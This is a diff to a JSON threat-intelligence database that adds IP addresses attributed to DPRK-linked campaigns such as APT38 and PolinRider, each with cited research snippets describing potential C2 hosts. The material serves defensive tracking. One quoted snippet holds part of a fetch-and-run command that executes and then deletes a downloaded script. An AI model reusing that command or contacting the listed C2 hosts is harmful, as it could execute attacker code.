           "source_sha256": "b15b89980cb446f85eecbccf7ee459d262c9ff7799cb7a9572559c9e16fe2be0"
+        },
+        {
+          "url": "https://michalkoczwara.substack.com/p/tracking-lazarus-group-cryptocore",
+          "title": "Tracking Lazarus Group CryptoCore Infrastructure Through Certificates and Historical Records",
+          "publisher": "MichaelKoczwara",
+          "published": "2026-12-06",
+          "context": "…163.5.254.207 ( :443 | AS400897 Petrosky Cloud LLC) — Bridge host sharing exact localhost leaf cert (C15) with Ultahost :7443 & :8444 83.136.208.48 ( :443 | AS400897 Petrosky Cloud LLC) — Endpoint supplied to macOS services backdoor ( neverzyro.xyz pDNS) 188.227.196.252 ( :443 |…",
+          "context_origin": "text",
+          "section": "Indicators of Compromise (IOCs)",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "27a89100d03bd74c16ab1a30e3249002308737b36d1e43b40fcbbc769d5bda80"
         }
       ]
     },
@@ -412404,6 +414702,96 @@
       ]
     },
     {
+      "id": "ip-address-5031d4ccc387",
+      "ioc_type": "ip_address",
+      "value": "83.136.209.150",
+      "display": null,
+      "persona": null,
+      "campaign": [
+        "APT38"
+      ],
+      "first_seen": "2026-12-06",
+      "last_seen": "2026-12-06",
+      "extraction": {
+        "method": "regex",
+        "model": null,
+        "grounded": true
+      },
+      "sources": [
+        {
+          "url": "https://michalkoczwara.substack.com/p/tracking-lazarus-group-cryptocore",
+          "title": "Tracking Lazarus Group CryptoCore Infrastructure Through Certificates and Historical Records",
+          "publisher": "MichaelKoczwara",
+          "published": "2026-12-06",
+          "context": "…Candidate C2s, Lures & Historical pDNS 38.69.14.116:443 (AS400897) — Potential C2 188.227.197.161:443 (AS400897) — Potential C2 83.136.209.150:443 (AS400897) — api.freevoter.shop host; Potential C2 83.136.209.157:443 (AS400897) — vercel.testingbox.xyz host; Potential C2…",
+          "context_origin": "text",
+          "section": "Indicators of Compromise (IOCs)",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "27a89100d03bd74c16ab1a30e3249002308737b36d1e43b40fcbbc769d5bda80"
+        }
+      ]
+    },
+    {
+      "id": "ip-address-f832038eb7b6",
+      "ioc_type": "ip_address",
+      "value": "83.136.209.157",
+      "display": null,
+      "persona": null,
+      "campaign": [
+        "APT38"
+      ],
+      "first_seen": "2026-12-06",
+      "last_seen": "2026-12-06",
+      "extraction": {
+        "method": "regex",
+        "model": null,
+        "grounded": true
+      },
+      "sources": [
+        {
+          "url": "https://michalkoczwara.substack.com/p/tracking-lazarus-group-cryptocore",
+          "title": "Tracking Lazarus Group CryptoCore Infrastructure Through Certificates and Historical Records",
+          "publisher": "MichaelKoczwara",
+          "published": "2026-12-06",
+          "context": "…Potential C2 188.227.197.161:443 (AS400897) — Potential C2 83.136.209.150:443 (AS400897) — api.freevoter.shop host; Potential C2 83.136.209.157:443 (AS400897) — vercel.testingbox.xyz host; Potential C2 83.136.209.189:443 (AS400897) — api.datastorage.store host; Potential C2…",
+          "context_origin": "text",
+          "section": "Indicators of Compromise (IOCs)",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "27a89100d03bd74c16ab1a30e3249002308737b36d1e43b40fcbbc769d5bda80"
+        }
+      ]
+    },
+    {
+      "id": "ip-address-a9578b9a43cc",
+      "ioc_type": "ip_address",
+      "value": "83.136.209.189",
+      "display": null,
+      "persona": null,
+      "campaign": [
+        "APT38"
+      ],
+      "first_seen": "2026-12-06",
+      "last_seen": "2026-12-06",
+      "extraction": {
+        "method": "regex",
+        "model": null,
+        "grounded": true
+      },
+      "sources": [
+        {
+          "url": "https://michalkoczwara.substack.com/p/tracking-lazarus-group-cryptocore",
+          "title": "Tracking Lazarus Group CryptoCore Infrastructure Through Certificates and Historical Records",
+          "publisher": "MichaelKoczwara",
+          "published": "2026-12-06",
+          "context": "…Banner fingerprint prefix 2f78e4795342…: 83.136.209.189 — api.datastorage.store.…",
+          "context_origin": "text",
+          "section": "Additional services with partial profile matches",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "27a89100d03bd74c16ab1a30e3249002308737b36d1e43b40fcbbc769d5bda80"
+        }
+      ]
+    },
+    {
       "id": "ip-address-067f46d4c044",
       "ioc_type": "ip_address",
       "value": "83.136.209.22",
@@ -412413,7 +414801,7 @@
         "APT38"
       ],
       "first_seen": "2026-04-16",
-      "last_seen": "2026-05-28",
+      "last_seen": "2026-12-06",
       "extraction": {
         "method": "regex",
         "model": null,
@@ -412452,6 +414840,77 @@
           "section": "Microsoft Defender XDR",
           "pulled_at": "2026-09-12",
           "source_sha256": "b15b89980cb446f85eecbccf7ee459d262c9ff7799cb7a9572559c9e16fe2be0"
+        },
+        {
+          "url": "https://michalkoczwara.substack.com/p/tracking-lazarus-group-cryptocore",
+          "title": "Tracking Lazarus Group CryptoCore Infrastructure Through Certificates and Historical Records",
+          "publisher": "MichaelKoczwara",
+          "published": "2026-12-06",
+          "context": "…for reading! Subscribe for free to receive new posts and support my work. Subscribe Two certificate matches connect 83.136.209.22 , 104.145.210.107 and 163.5.254.207 .…",
+          "context_origin": "text",
+          "section": "TL;DR",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "27a89100d03bd74c16ab1a30e3249002308737b36d1e43b40fcbbc769d5bda80"
+        }
+      ]
+    },
+    {
+      "id": "ip-address-2854071558a8",
+      "ioc_type": "ip_address",
+      "value": "83.136.209.24",
+      "display": null,
+      "persona": null,
+      "campaign": [
+        "APT38"
+      ],
+      "first_seen": "2026-12-06",
+      "last_seen": "2026-12-06",
+      "extraction": {
+        "method": "regex",
+        "model": null,
+        "grounded": true
+      },
+      "sources": [
+        {
+          "url": "https://michalkoczwara.substack.com/p/tracking-lazarus-group-cryptocore",
+          "title": "Tracking Lazarus Group CryptoCore Infrastructure Through Certificates and Historical Records",
+          "publisher": "MichaelKoczwara",
+          "published": "2026-12-06",
+          "context": "…Another PetroSky group centres on signsafe.xyz at 83.136.211.133:443 .Its HTTP/TLS profile matched 83.136.208.164, 83.136.209.24 and 83.136.209.29 .…",
+          "context_origin": "text",
+          "section": "Hosting providers and correlations",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "27a89100d03bd74c16ab1a30e3249002308737b36d1e43b40fcbbc769d5bda80"
+        }
+      ]
+    },
+    {
+      "id": "ip-address-cd8c62f0d14b",
+      "ioc_type": "ip_address",
+      "value": "83.136.209.29",
+      "display": null,
+      "persona": null,
+      "campaign": [
+        "APT38"
+      ],
+      "first_seen": "2026-12-06",
+      "last_seen": "2026-12-06",
+      "extraction": {
+        "method": "regex",
+        "model": null,
+        "grounded": true
+      },
+      "sources": [
+        {
+          "url": "https://michalkoczwara.substack.com/p/tracking-lazarus-group-cryptocore",
+          "title": "Tracking Lazarus Group CryptoCore Infrastructure Through Certificates and Historical Records",
+          "publisher": "MichaelKoczwara",
+          "published": "2026-12-06",
+          "context": "…Another PetroSky group centres on signsafe.xyz at 83.136.211.133:443 .Its HTTP/TLS profile matched 83.136.208.164, 83.136.209.24 and 83.136.209.29 .…",
+          "context_origin": "text",
+          "section": "Hosting providers and correlations",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "27a89100d03bd74c16ab1a30e3249002308737b36d1e43b40fcbbc769d5bda80"
         }
       ]
     },
@@ -412465,7 +414924,7 @@
         "APT38"
       ],
       "first_seen": "2026-04-16",
-      "last_seen": "2026-06-24",
+      "last_seen": "2026-12-06",
       "extraction": {
         "method": "regex",
         "model": null,
@@ -412504,6 +414963,107 @@
           "section": "Microsoft Defender XDR",
           "pulled_at": "2026-09-12",
           "source_sha256": "b15b89980cb446f85eecbccf7ee459d262c9ff7799cb7a9572559c9e16fe2be0"
+        },
+        {
+          "url": "https://michalkoczwara.substack.com/p/tracking-lazarus-group-cryptocore",
+          "title": "Tracking Lazarus Group CryptoCore Infrastructure Through Certificates and Historical Records",
+          "publisher": "MichaelKoczwara",
+          "published": "2026-12-06",
+          "context": "…com.apple.cli & PowerShell implants 83.136.211.133 ( :443 | AS400897 Petrosky Cloud LLC) — Host for signsafe.xyz (RealTimeTroy C2) 83.136.210.180 ( :5202 , :7365 , :8443 | AS400897 Petrosky Cloud LLC) — Host for check02id.com (backdoor beaconing & screenshot exfil) 188.227.197.136…",
+          "context_origin": "text",
+          "section": "Indicators of Compromise (IOCs)",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "27a89100d03bd74c16ab1a30e3249002308737b36d1e43b40fcbbc769d5bda80"
+        }
+      ]
+    },
+    {
+      "id": "ip-address-907878da413d",
+      "ioc_type": "ip_address",
+      "value": "83.136.210.185",
+      "display": null,
+      "persona": null,
+      "campaign": [
+        "APT38"
+      ],
+      "first_seen": "2026-12-06",
+      "last_seen": "2026-12-06",
+      "extraction": {
+        "method": "regex",
+        "model": null,
+        "grounded": true
+      },
+      "sources": [
+        {
+          "url": "https://michalkoczwara.substack.com/p/tracking-lazarus-group-cryptocore",
+          "title": "Tracking Lazarus Group CryptoCore Infrastructure Through Certificates and Historical Records",
+          "publisher": "MichaelKoczwara",
+          "published": "2026-12-06",
+          "context": "…(AS400897) — vercel.testingbox.xyz host; Potential C2 83.136.209.189:443 (AS400897) — api.datastorage.store host; Potential C2 83.136.210.185:443 , :5001 (AS400897) — api.addressstore.space Potential C2 83.136.210.224:10250 (AS400897) — k3s cert; Potential C2…",
+          "context_origin": "text",
+          "section": "Indicators of Compromise (IOCs)",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "27a89100d03bd74c16ab1a30e3249002308737b36d1e43b40fcbbc769d5bda80"
+        }
+      ]
+    },
+    {
+      "id": "ip-address-d4db7e6c6fdf",
+      "ioc_type": "ip_address",
+      "value": "83.136.210.224",
+      "display": null,
+      "persona": null,
+      "campaign": [
+        "APT38"
+      ],
+      "first_seen": "2026-12-06",
+      "last_seen": "2026-12-06",
+      "extraction": {
+        "method": "regex",
+        "model": null,
+        "grounded": true
+      },
+      "sources": [
+        {
+          "url": "https://michalkoczwara.substack.com/p/tracking-lazarus-group-cryptocore",
+          "title": "Tracking Lazarus Group CryptoCore Infrastructure Through Certificates and Historical Records",
+          "publisher": "MichaelKoczwara",
+          "published": "2026-12-06",
+          "context": "…(AS400897) — api.datastorage.store host; Potential C2 83.136.210.185:443 , :5001 (AS400897) — api.addressstore.space Potential C2 83.136.210.224:10250 (AS400897) — k3s cert; Potential C2 83.136.210.229:443 (AS400897) — betadrive.online host; shared JARM with staging IP…",
+          "context_origin": "text",
+          "section": "Indicators of Compromise (IOCs)",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "27a89100d03bd74c16ab1a30e3249002308737b36d1e43b40fcbbc769d5bda80"
+        }
+      ]
+    },
+    {
+      "id": "ip-address-a26ae18ab548",
+      "ioc_type": "ip_address",
+      "value": "83.136.210.229",
+      "display": null,
+      "persona": null,
+      "campaign": [
+        "APT38"
+      ],
+      "first_seen": "2026-12-06",
+      "last_seen": "2026-12-06",
+      "extraction": {
+        "method": "regex",
+        "model": null,
+        "grounded": true
+      },
+      "sources": [
+        {
+          "url": "https://michalkoczwara.substack.com/p/tracking-lazarus-group-cryptocore",
+          "title": "Tracking Lazarus Group CryptoCore Infrastructure Through Certificates and Historical Records",
+          "publisher": "MichaelKoczwara",
+          "published": "2026-12-06",
+          "context": "…83.136.210.185:443 , :5001 (AS400897) — api.addressstore.space Potential C2 83.136.210.224:10250 (AS400897) — k3s cert; Potential C2 83.136.210.229:443 (AS400897) — betadrive.online host; shared JARM with staging IP 188.227.197.136 83.136.211.61:443 (AS400897) — app.beautify.click…",
+          "context_origin": "text",
+          "section": "Indicators of Compromise (IOCs)",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "27a89100d03bd74c16ab1a30e3249002308737b36d1e43b40fcbbc769d5bda80"
         }
       ]
     },
@@ -412594,6 +415154,186 @@
           "section": "IOCs",
           "pulled_at": "2026-09-12",
           "source_sha256": "a35ea827ec0dae3e8fcbbe8798e16aa197d51c9cd183cfed1ddee7da688fdfde"
+        }
+      ]
+    },
+    {
+      "id": "ip-address-0158c7033c19",
+      "ioc_type": "ip_address",
+      "value": "83.136.211.133",
+      "display": null,
+      "persona": null,
+      "campaign": [
+        "APT38"
+      ],
+      "first_seen": "2026-12-06",
+      "last_seen": "2026-12-06",
+      "extraction": {
+        "method": "regex",
+        "model": null,
+        "grounded": true
+      },
+      "sources": [
+        {
+          "url": "https://michalkoczwara.substack.com/p/tracking-lazarus-group-cryptocore",
+          "title": "Tracking Lazarus Group CryptoCore Infrastructure Through Certificates and Historical Records",
+          "publisher": "MichaelKoczwara",
+          "published": "2026-12-06",
+          "context": "…Another PetroSky group centres on signsafe.xyz at 83.136.211.133:443 .Its HTTP/TLS profile matched 83.136.208.164, 83.136.209.24 and 83.136.209.29 .…",
+          "context_origin": "text",
+          "section": "Hosting providers and correlations",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "27a89100d03bd74c16ab1a30e3249002308737b36d1e43b40fcbbc769d5bda80"
+        }
+      ]
+    },
+    {
+      "id": "ip-address-d030484a0d0f",
+      "ioc_type": "ip_address",
+      "value": "83.136.211.160",
+      "display": null,
+      "persona": null,
+      "campaign": [
+        "APT38"
+      ],
+      "first_seen": "2026-12-06",
+      "last_seen": "2026-12-06",
+      "extraction": {
+        "method": "regex",
+        "model": null,
+        "grounded": true
+      },
+      "sources": [
+        {
+          "url": "https://michalkoczwara.substack.com/p/tracking-lazarus-group-cryptocore",
+          "title": "Tracking Lazarus Group CryptoCore Infrastructure Through Certificates and Historical Records",
+          "publisher": "MichaelKoczwara",
+          "published": "2026-12-06",
+          "context": "…(AS400897) — app.beautify.click host; Potential C2 83.136.211.81:443 (AS400897) — api.mediastorage.online host; Potential C2 83.136.211.160:443 (AS400897) — chipsupport.us host; JARM matches Curio node 83.136.209.22:7443 83.136.211.181:443 (AS400897) — api.secondcloud.store…",
+          "context_origin": "text",
+          "section": "Indicators of Compromise (IOCs)",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "27a89100d03bd74c16ab1a30e3249002308737b36d1e43b40fcbbc769d5bda80"
+        }
+      ]
+    },
+    {
+      "id": "ip-address-21ff0d060cb8",
+      "ioc_type": "ip_address",
+      "value": "83.136.211.181",
+      "display": null,
+      "persona": null,
+      "campaign": [
+        "APT38"
+      ],
+      "first_seen": "2026-12-06",
+      "last_seen": "2026-12-06",
+      "extraction": {
+        "method": "regex",
+        "model": null,
+        "grounded": true
+      },
+      "sources": [
+        {
+          "url": "https://michalkoczwara.substack.com/p/tracking-lazarus-group-cryptocore",
+          "title": "Tracking Lazarus Group CryptoCore Infrastructure Through Certificates and Historical Records",
+          "publisher": "MichaelKoczwara",
+          "published": "2026-12-06",
+          "context": "…host; Potential C2 83.136.211.160:443 (AS400897) — chipsupport.us host; JARM matches Curio node 83.136.209.22:7443 83.136.211.181:443 (AS400897) — api.secondcloud.store host; Potential C2 83.136.211.217:443 (AS400897) — api.fireemail.xyz host; Potential C2…",
+          "context_origin": "text",
+          "section": "Indicators of Compromise (IOCs)",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "27a89100d03bd74c16ab1a30e3249002308737b36d1e43b40fcbbc769d5bda80"
+        }
+      ]
+    },
+    {
+      "id": "ip-address-b103e8f1b7ed",
+      "ioc_type": "ip_address",
+      "value": "83.136.211.217",
+      "display": null,
+      "persona": null,
+      "campaign": [
+        "APT38"
+      ],
+      "first_seen": "2026-12-06",
+      "last_seen": "2026-12-06",
+      "extraction": {
+        "method": "regex",
+        "model": null,
+        "grounded": true
+      },
+      "sources": [
+        {
+          "url": "https://michalkoczwara.substack.com/p/tracking-lazarus-group-cryptocore",
+          "title": "Tracking Lazarus Group CryptoCore Infrastructure Through Certificates and Historical Records",
+          "publisher": "MichaelKoczwara",
+          "published": "2026-12-06",
+          "context": "…host; JARM matches Curio node 83.136.209.22:7443 83.136.211.181:443 (AS400897) — api.secondcloud.store host; Potential C2 83.136.211.217:443 (AS400897) — api.fireemail.xyz host; Potential C2 163.5.254.32:443 (AS400897) — pro.monograph.blog host; Potential C2…",
+          "context_origin": "text",
+          "section": "Indicators of Compromise (IOCs)",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "27a89100d03bd74c16ab1a30e3249002308737b36d1e43b40fcbbc769d5bda80"
+        }
+      ]
+    },
+    {
+      "id": "ip-address-86b5f2983110",
+      "ioc_type": "ip_address",
+      "value": "83.136.211.61",
+      "display": null,
+      "persona": null,
+      "campaign": [
+        "APT38"
+      ],
+      "first_seen": "2026-12-06",
+      "last_seen": "2026-12-06",
+      "extraction": {
+        "method": "regex",
+        "model": null,
+        "grounded": true
+      },
+      "sources": [
+        {
+          "url": "https://michalkoczwara.substack.com/p/tracking-lazarus-group-cryptocore",
+          "title": "Tracking Lazarus Group CryptoCore Infrastructure Through Certificates and Historical Records",
+          "publisher": "MichaelKoczwara",
+          "published": "2026-12-06",
+          "context": "…— k3s cert; Potential C2 83.136.210.229:443 (AS400897) — betadrive.online host; shared JARM with staging IP 188.227.197.136 83.136.211.61:443 (AS400897) — app.beautify.click host; Potential C2 83.136.211.81:443 (AS400897) — api.mediastorage.online host; Potential C2…",
+          "context_origin": "text",
+          "section": "Indicators of Compromise (IOCs)",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "27a89100d03bd74c16ab1a30e3249002308737b36d1e43b40fcbbc769d5bda80"
+        }
+      ]
+    },
+    {
+      "id": "ip-address-e5aa8cef2744",
+      "ioc_type": "ip_address",
+      "value": "83.136.211.81",
+      "display": null,
+      "persona": null,
+      "campaign": [
+        "APT38"
+      ],
+      "first_seen": "2026-12-06",
+      "last_seen": "2026-12-06",
+      "extraction": {
+        "method": "regex",
+        "model": null,
+        "grounded": true
+      },
+      "sources": [
+        {
+          "url": "https://michalkoczwara.substack.com/p/tracking-lazarus-group-cryptocore",
+          "title": "Tracking Lazarus Group CryptoCore Infrastructure Through Certificates and Historical Records",
+          "publisher": "MichaelKoczwara",
+          "published": "2026-12-06",
+          "context": "…83.136.211.81 — api.mediastorage.online .…",
+          "context_origin": "text",
+          "section": "Additional services with partial profile matches",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "27a89100d03bd74c16ab1a30e3249002308737b36d1e43b40fcbbc769d5bda80"
         }
       ]
     },
@@ -416384,10 +419124,13 @@
       "display": null,
       "persona": null,
       "campaign": [
-        "Contagious Interview"
+        "Contagious Interview",
+        "PolinRider",
+        "Kimsuky",
+        "Moonstone Sleet"
       ],
       "first_seen": "2025-10-20",
-      "last_seen": "2026-11-24",
+      "last_seen": "2026-12-06",
       "extraction": {
         "method": "regex",
         "model": null,
@@ -416448,6 +419191,17 @@
           "section": null,
           "pulled_at": "2026-09-18",
           "source_sha256": "7e2ecd1760424073aaea3db203939eb42275f01a9841fe10c948893702dbae2f"
+        },
+        {
+          "url": "https://research.veryserious.systems/dprk-infrastructure-mapped",
+          "title": "Putting DPRK infrastructure on the map",
+          "publisher": "veryserious.systems",
+          "published": "2026-12-06",
+          "context": "…2026-11-09 tracked IP Italy 5.253.43.122 88.218.0.78 WaterPlum 2026-11-09 ..…",
+          "context_origin": "text",
+          "section": "WaterPlum — 79 indicators",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "a5429b9dadc32bb51cbf1978ce009ba8c98f1b027207918f431522298ae27972"
         }
       ]
     },
@@ -417014,6 +419768,36 @@
       ]
     },
     {
+      "id": "ip-address-4c14d9555589",
+      "ioc_type": "ip_address",
+      "value": "89.163.155.33",
+      "display": null,
+      "persona": null,
+      "campaign": [
+        "APT38"
+      ],
+      "first_seen": "2026-12-06",
+      "last_seen": "2026-12-06",
+      "extraction": {
+        "method": "regex",
+        "model": null,
+        "grounded": true
+      },
+      "sources": [
+        {
+          "url": "https://michalkoczwara.substack.com/p/tracking-lazarus-group-cryptocore",
+          "title": "Tracking Lazarus Group CryptoCore Infrastructure Through Certificates and Historical Records",
+          "publisher": "MichaelKoczwara",
+          "published": "2026-12-06",
+          "context": "…A separate captured download from the same URL on 89.163.155.33 was a 10,072,064-byte MSI with ScreenConnect Software in its metadata.…",
+          "context_origin": "text",
+          "section": "An exact match to Kaspersky AppleScript URL",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "27a89100d03bd74c16ab1a30e3249002308737b36d1e43b40fcbbc769d5bda80"
+        }
+      ]
+    },
+    {
       "id": "ip-address-0f18cb112a8c",
       "ioc_type": "ip_address",
       "value": "89.187.161.180",
@@ -417230,6 +420014,39 @@
           "section": null,
           "pulled_at": "2026-09-18",
           "source_sha256": "7e2ecd1760424073aaea3db203939eb42275f01a9841fe10c948893702dbae2f"
+        }
+      ]
+    },
+    {
+      "id": "ip-address-b93656cdc5e0",
+      "ioc_type": "ip_address",
+      "value": "89.19.222.25",
+      "display": null,
+      "persona": null,
+      "campaign": [
+        "Contagious Interview",
+        "PolinRider",
+        "Kimsuky",
+        "Moonstone Sleet"
+      ],
+      "first_seen": "2026-12-06",
+      "last_seen": "2026-12-06",
+      "extraction": {
+        "method": "regex",
+        "model": null,
+        "grounded": true
+      },
+      "sources": [
+        {
+          "url": "https://research.veryserious.systems/dprk-infrastructure-mapped",
+          "title": "Putting DPRK infrastructure on the map",
+          "publisher": "veryserious.systems",
+          "published": "2026-12-06",
+          "context": "…2026-11-02 tracked IP AS149440 EVOXTSDNBHD-AS-AP - Evoxt Sdn.… United States 23-27-202-27.ip.evoxt.io 89.19.222.25 UNC5342 2026-11-02 ..…",
+          "context_origin": "text",
+          "section": "UNC5342 — 25 indicators",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "a5429b9dadc32bb51cbf1978ce009ba8c98f1b027207918f431522298ae27972"
         }
       ]
     },
@@ -418452,10 +421269,12 @@
         "PolinRider",
         "Contagious Interview",
         "EtherHiding",
-        "NullReceiver"
+        "NullReceiver",
+        "Kimsuky",
+        "Moonstone Sleet"
       ],
       "first_seen": "2026-09-30",
-      "last_seen": "2026-11-24",
+      "last_seen": "2026-12-06",
       "extraction": {
         "method": "regex",
         "model": null,
@@ -418516,6 +421335,17 @@
           "section": "The attacker's server history is public",
           "pulled_at": "2026-11-16",
           "source_sha256": "cbeefd692d96d0cd2189268b7a968233453683279b3a1c044e0f9746a3ec3c0d"
+        },
+        {
+          "url": "https://research.veryserious.systems/dprk-infrastructure-mapped",
+          "title": "Putting DPRK infrastructure on the map",
+          "publisher": "veryserious.systems",
+          "published": "2026-12-06",
+          "context": "…2026-11-29 tracked IP AS212477 ROYALE-AS RoyaleHosting BV The Netherlands hosted-by.royalehosting.net 91.218.183.174 PolinRider 2026-11-29 ..…",
+          "context_origin": "text",
+          "section": "PolinRider — 16 indicators",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "a5429b9dadc32bb51cbf1978ce009ba8c98f1b027207918f431522298ae27972"
         }
       ]
     },
@@ -421182,6 +424012,39 @@
       ]
     },
     {
+      "id": "ip-address-c88522b801fa",
+      "ioc_type": "ip_address",
+      "value": "95.135.181.15",
+      "display": null,
+      "persona": null,
+      "campaign": [
+        "Contagious Interview",
+        "PolinRider",
+        "Kimsuky",
+        "Moonstone Sleet"
+      ],
+      "first_seen": "2026-12-06",
+      "last_seen": "2026-12-06",
+      "extraction": {
+        "method": "regex",
+        "model": null,
+        "grounded": true
+      },
+      "sources": [
+        {
+          "url": "https://research.veryserious.systems/dprk-infrastructure-mapped",
+          "title": "Putting DPRK infrastructure on the map",
+          "publisher": "veryserious.systems",
+          "published": "2026-12-06",
+          "context": "…Russia 89.19.222.25 95.135.181.15 UNC5342 2026-11-02 ..…",
+          "context_origin": "text",
+          "section": "UNC5342 — 25 indicators",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "a5429b9dadc32bb51cbf1978ce009ba8c98f1b027207918f431522298ae27972"
+        }
+      ]
+    },
+    {
       "id": "ip-address-911f135dd0f0",
       "ioc_type": "ip_address",
       "value": "95.135.181.151",
@@ -421189,10 +424052,12 @@
       "persona": null,
       "campaign": [
         "PolinRider",
-        "Contagious Interview"
+        "Contagious Interview",
+        "Kimsuky",
+        "Moonstone Sleet"
       ],
       "first_seen": "2026-11-04",
-      "last_seen": "2026-12-01",
+      "last_seen": "2026-12-06",
       "extraction": {
         "method": "regex",
         "model": null,
@@ -421264,6 +424129,17 @@
           "section": "Timeline",
           "pulled_at": "2026-12-01",
           "source_sha256": "a63e76b00fcb5e2995c61e036fc6358ea18a71ffdb242d1e4607e9cd54e10b68"
+        },
+        {
+          "url": "https://research.veryserious.systems/dprk-infrastructure-mapped",
+          "title": "Putting DPRK infrastructure on the map",
+          "publisher": "veryserious.systems",
+          "published": "2026-12-06",
+          "context": "…2026-11-29 tracked IP AS149440 EVOXTSDNBHD-AS-AP - Evoxt Sdn.… United Kingdom 91-218-183-174.ip.evoxt.io 95.135.181.151 PolinRider 2026-11-05 ..…",
+          "context_origin": "text",
+          "section": "PolinRider — 16 indicators",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "a5429b9dadc32bb51cbf1978ce009ba8c98f1b027207918f431522298ae27972"
         }
       ]
     },
@@ -421275,10 +424151,12 @@
       "persona": null,
       "campaign": [
         "PolinRider",
-        "Contagious Interview"
+        "Contagious Interview",
+        "Kimsuky",
+        "Moonstone Sleet"
       ],
       "first_seen": "2026-11-24",
-      "last_seen": "2026-12-01",
+      "last_seen": "2026-12-06",
       "extraction": {
         "method": "regex",
         "model": null,
@@ -421317,6 +424195,39 @@
           "section": "At a glance",
           "pulled_at": "2026-12-01",
           "source_sha256": "a63e76b00fcb5e2995c61e036fc6358ea18a71ffdb242d1e4607e9cd54e10b68"
+        },
+        {
+          "url": "https://fullchecksecurity.com/posts/polinrider-bot-server-editor-injection/",
+          "title": "PolinRider hands its victims to a second server that rewrites VS Code, Cursor and npm on its own",
+          "publisher": "Full Check Security",
+          "published": "2026-12-04",
+          "context": "…&& node 1.js && rm -f 1.js\", \"<request id>\"] That’s a different host on a different provider (AS215381, GB) from the loader C2 at 95.135.181.84 .…",
+          "context_origin": "text",
+          "section": "The hand-off #",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "14ce939b80a19c08497c30a246e8dfa25213ab6125a3c71a04ca240982f066d2"
+        },
+        {
+          "url": "https://fullchecksecurity.com/posts/polinrider-otter-warrior-hirelens",
+          "title": "One day mapping PolinRider from both ends: Otter Warrior, a recruiter tool that asks for your GitHub token, and what the operators are doing this week",
+          "publisher": "Full Check Security",
+          "published": "2026-12-04",
+          "context": "…16 November: first pull of the stage code from 95.135.181.84 .…",
+          "context_origin": "text",
+          "section": "2. How the day went #",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "a95180736d84322cdde11707fcdfcaad72ca1c8a0f433821863dd521a72c6b76"
+        },
+        {
+          "url": "https://research.veryserious.systems/dprk-infrastructure-mapped",
+          "title": "Putting DPRK infrastructure on the map",
+          "publisher": "veryserious.systems",
+          "published": "2026-12-06",
+          "context": "…France 95.135.181.151 95.135.181.84 PolinRider 2026-11-13 ..…",
+          "context_origin": "text",
+          "section": "PolinRider — 16 indicators",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "a5429b9dadc32bb51cbf1978ce009ba8c98f1b027207918f431522298ae27972"
         }
       ]
     },
@@ -422376,10 +425287,13 @@
       "display": null,
       "persona": null,
       "campaign": [
-        "Contagious Interview"
+        "Contagious Interview",
+        "PolinRider",
+        "Kimsuky",
+        "Moonstone Sleet"
       ],
       "first_seen": "2026-01-20",
-      "last_seen": "2026-04-01",
+      "last_seen": "2026-12-06",
       "extraction": {
         "method": "regex",
         "model": null,
@@ -422407,6 +425321,17 @@
           "section": "Capabilities: What Stage One Could Do",
           "pulled_at": "2026-09-18",
           "source_sha256": "b8d2f140ebfac6b5e823fc90a22db959b8138a3bc9b815ce168f69c41640196c"
+        },
+        {
+          "url": "https://research.veryserious.systems/dprk-infrastructure-mapped",
+          "title": "Putting DPRK infrastructure on the map",
+          "publisher": "veryserious.systems",
+          "published": "2026-12-06",
+          "context": "…2026-11-09 tracked IP AS9009 M247 M247 Europe SRL United Kingdom 88.218.0.78 95.216.37.186 WaterPlum 2026-11-09 ..…",
+          "context_origin": "text",
+          "section": "WaterPlum — 79 indicators",
+          "pulled_at": "2026-12-11",
+          "source_sha256": "a5429b9dadc32bb51cbf1978ce009ba8c98f1b027207918f431522298ae27972"
         }
       ]
     },
